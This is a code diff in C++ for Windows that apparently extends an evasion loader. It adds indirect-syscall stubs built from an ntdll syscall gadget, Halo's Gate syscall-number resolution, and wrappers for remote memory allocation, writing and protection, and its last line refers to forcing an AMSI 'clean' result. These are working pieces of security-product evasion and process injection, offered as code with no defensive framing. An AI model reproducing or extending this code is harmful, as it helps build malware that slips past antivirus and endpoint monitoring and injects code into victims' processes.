@@ -53,6 +53,15 @@ static bool InitGadget() {
     if (!n) return false;
     auto* dos = (PIMAGE_DOS_HEADER)n;
     auto* nt = (PIMAGE_NT_HEADERS)((PBYTE)n + dos->e_lfanew);
+    // derive from a real stub rather than the first syscall;ret in the image
+    BYTE* p = (BYTE*)GetProcAddress(n, "NtClose");
+    if (p && p[0] == 0x4C && p[1] == 0x8B && p[2] == 0xD1) {
+        for (int i = 0; i < 0x20; i++)
+            if (p[i] == 0x0F && p[i + 1] == 0x05 && p[i + 2] == 0xC3) {
+                g_sys_gadget = p + i;
+                return true;
+            }
+    }
     auto* sec = IMAGE_FIRST_SECTION(nt);
     for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++, sec++) {
         if (!(sec->Characteristics & IMAGE_SCN_MEM_EXECUTE)) continue;
@@ -76,20 +85,77 @@ static DWORD Ssn(const char* name) {
     for (int i = 0; i < 24; i++)
         if (p[i] == 0xB8 && p[i + 5] == 0x00 && p[i + 6] == 0x00)
             return *(DWORD*)(p + i + 1);
+
+    // Halo's Gate: walk neighbours and adjust by the index delta
+    for (int d = 1; d < 64; d++) {
+        for (int s = -1; s <= 1; s += 2) {
+            BYTE* q = p + s * d * 32;
+            if (q[0] == 0x4C && q[1] == 0x8B && q[2] == 0xD1 && q[3] == 0xB8)
+                return *(DWORD*)(q + 4) + (DWORD)(-s * d);
+        }
+    }
     return 0;
 }
 
+struct StubSlot { const char* name; void* p; };
+static StubSlot g_slots[24];
+
+// one page for all stubs, flipped to RX once after the first allocation
 static void* SysStub(const char* name) {
+    for (auto& s : g_slots) if (s.name && !strcmp(s.name, name)) return s.p;
     if (!g_sys_gadget) return nullptr;
-    DWORD s = Ssn(name);
-    if (!s) return nullptr;
-    BYTE* m = (BYTE*)VirtualAlloc(nullptr, 32, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
-    if (!m) return nullptr;
+    DWORD ssn = Ssn(name);
+    if (!ssn) return nullptr;
+
+    static BYTE* page = nullptr;
+    static int used = 0;
+    if (!page) {
+        page = (BYTE*)VirtualAlloc(nullptr, 4096, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+        if (!page) return nullptr;
+    }
+    if (used >= 4096 / 32) return nullptr;
+
+    BYTE* m = page + used * 32;
+    used++;
     const BYTE code[] = { 0x4C,0x8B,0xD1, 0xB8,0,0,0,0, 0xFF,0x25,0,0,0,0,0, 0,0,0,0,0,0,0,0 };
     memcpy(m, code, sizeof(code));
-    *(DWORD*)(m + 4) = s;
+    *(DWORD*)(m + 4) = ssn;
     *(ULONGLONG*)(m + 14) = (ULONGLONG)g_sys_gadget;
+
+    for (auto& sl : g_slots) if (!sl.name) { sl.name = name; sl.p = m; break; }
     return m;
+}
+
+typedef NTSTATUS(NTAPI* tNtAVM)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);
+typedef NTSTATUS(NTAPI* tNtWVM)(HANDLE, PVOID, PVOID, SIZE_T, PSIZE_T);
+typedef NTSTATUS(NTAPI* tNtPVM)(HANDLE, PVOID*, PSIZE_T, ULONG, PULONG);
+typedef NTSTATUS(NTAPI* tNtCV)(HANDLE, PVOID, PVOID, ULONG);
+
+static LPVOID WINAPI NtVAE(HANDLE p, LPVOID a, SIZE_T sz, DWORD alloc, DWORD prot) {
+    static tNtAVM f;
+    if (!f) f = (tNtAVM)SysStub("NtAllocateVirtualMemory");
+    if (!f) return nullptr;
+    PVOID b = a; SIZE_T n = sz;
+    if (f(p, &b, 0, &n, alloc, prot) < 0) return nullptr;
+    return b;
+}
+static BOOL WINAPI NtWPM(HANDLE p, LPVOID d, LPCVOID s, SIZE_T n, SIZE_T* w) {
+    static tNtWVM f;
+    if (!f) f = (tNtWVM)SysStub("NtWriteVirtualMemory");
+    if (!f) return FALSE;
+    SIZE_T c = 0;
+    if (f(p, d, (PVOID)s, n, &c) < 0) return FALSE;
+    if (w) *w = c;
+    return TRUE;
+}
+static BOOL WINAPI NtVPE(HANDLE p, LPVOID a, SIZE_T n, DWORD pr, PDWORD old) {
+    static tNtPVM f;
+    if (!f) f = (tNtPVM)SysStub("NtProtectVirtualMemory");
+    if (!f) return FALSE;
+    PVOID b = a; SIZE_T sz = n; ULONG o = 0;
+    if (f(p, &b, &sz, pr, &o) < 0) return FALSE;
+    if (old) *old = o;
+    return TRUE;
 }
 
 // S_OK + AMSI_RESULT_CLEAN, and leave the caller's result pointer zeroed.
